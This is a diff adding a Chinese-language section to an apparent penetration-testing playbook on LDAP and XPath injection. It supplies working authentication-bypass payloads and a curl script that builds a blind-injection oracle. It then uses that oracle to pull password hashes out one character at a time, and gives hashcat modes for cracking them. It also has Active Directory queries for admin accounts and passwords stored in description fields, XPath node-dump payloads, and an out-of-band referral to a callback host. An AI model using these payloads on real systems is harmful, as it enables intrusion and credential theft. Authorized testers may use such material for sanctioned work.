@@ -136,6 +136,62 @@ python3 ldap_injection_scanner.py -u '<TARGET>/login' --data 'username=*&passwor
 python3 xpath_blind.py -u '<TARGET>/api/user/find?user=*' --prefix "' or substring(" --suffix " or '"
 ```
 
+### 补充：hunt-ldap 的可执行细节
+
+**先分清 AD 还是通用目录——这决定「能不能读哈希」**
+
+| | 通用 LDAP（OpenLDAP/389-DS） | Active Directory |
+|---|---|---|
+| 口令属性 | `userPassword` 可能存 `{SSHA}`/`{MD5}`/`{CRYPT}`，**ACL 允许时可读** | `unicodePwd` **只写不读**，任何 search 都拿不到 |
+| 哈希外带 | 可行 | 不可能（没有可读哈希属性） |
+| 有用属性 | `uid`/`cn`/`mail`/`userPassword` | `sAMAccountName`/`userPrincipalName`/`memberOf`/`description`（常有人手工塞明文口令） |
+
+`{SSHA}` 用 hashcat `-m 111`（`{SSHA256}`=1411、`{SSHA512}`=1711）；`{CRYPT}` 按 `$id$` 前缀选模式（`$1$`=500、`$6$`=1800）。报告里不要写「AD 哈希可读」。
+
+**括号必须平衡（RFC 4515）**：目标 filter 形如 `(&(uid=USER)(userPassword=PASS))`，payload 要把**整个** filter 补成合法表达式；少一个 `)` 只是 `InvalidSearchFilterException` = 语法错，不是绕过。
+
+```bash
+# 低噪声先试：纯通配后缀
+# 经典自平衡全真：
+#   *)(uid=*))(|(uid=*
+# AND NOT 恒真（不依赖 OR 语义）：
+#   admin)(!(userPassword=ZZZ))
+# C 后端 NUL 截断（把口令子句截掉）：
+#   admin)(uid=*))%00
+```
+
+**盲注要建「受控 oracle」，不要拿猜值当基准**：
+
+```bash
+probe () { curl -s -o /dev/null -w '%{size_download}' -X POST 'https://<TARGET>/api/login' \
+  -H 'Content-Type: application/json' -d "{\"username\":\"$1\",\"password\":\"x\"}"; }
+T=$(probe 'admin)(uid=*))(|(uid=*')                      # 已知 TRUE 类
+F=$(probe 'admin)(uid=NONEXIST_ZZZ))(|(uid=NONEXIST_ZZZ')  # 已知 FALSE 类
+[ "$T" = "$F" ] && echo "无长度 oracle → 改用状态码/body 标记/OOB"
+```
+
+有差之后逐位取 `userPassword` 前缀：`admin)(userPassword=<PREFIX><CHAR>*))(|(uid=*`，命中时 `size == T`；`{SSHA}` 开头就是 `{`+`S`+`S`...，一看到 `{` 就知道格式对了。
+
+**AD 枚举用「计数 oracle + 对照」**：先确认 `(sAMAccountName=zzqx_unlikely*)` 返回 ~0，再按 `a*`…`z*` 收用户名；随后直接打高价值属性：
+
+```text
+(&(sAMAccountName=*)(memberOf=*Domain Admins*))
+(description=*pw*)   (description=*pass*)   (info=*pass*)
+```
+
+**XPath 没有注释语法**——引号和方括号必须自平衡，别照 SQLi 的思路塞 `--`。可直接用的取值 payload：
+
+```text
+' or '1'='1
+admin' or '1'='1' or 'a'='b                       # 引号平衡的恒真
+x'] | //user/* | //user[name()='x                 # 盲注：一次 dump 全部 user 节点
+*[contains(name(),'pass')]                        # 节点名/属性名探测
+```
+
+**OOB 是唯一零歧义的证据**：某些 JNDI/LDAP 栈会去解析 referral，把 URL 指向 Collaborator——`(uid=*))(referral=ldap://<COLLAB>/x)`，Collaborator 收到 LDAP/DNS 命中即服务端侧证明；盲注场景优先挣这一条。
+
+**拿到 LDAP 凭据后回头验证推断**：`ldapsearch -x -H ldap://<AD_HOST> -D 'CORP\user' -w '<PW>' -b 'dc=corp,dc=local' '(&(objectClass=user)(sAMAccountName=admin*))' sAMAccountName memberOf`。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
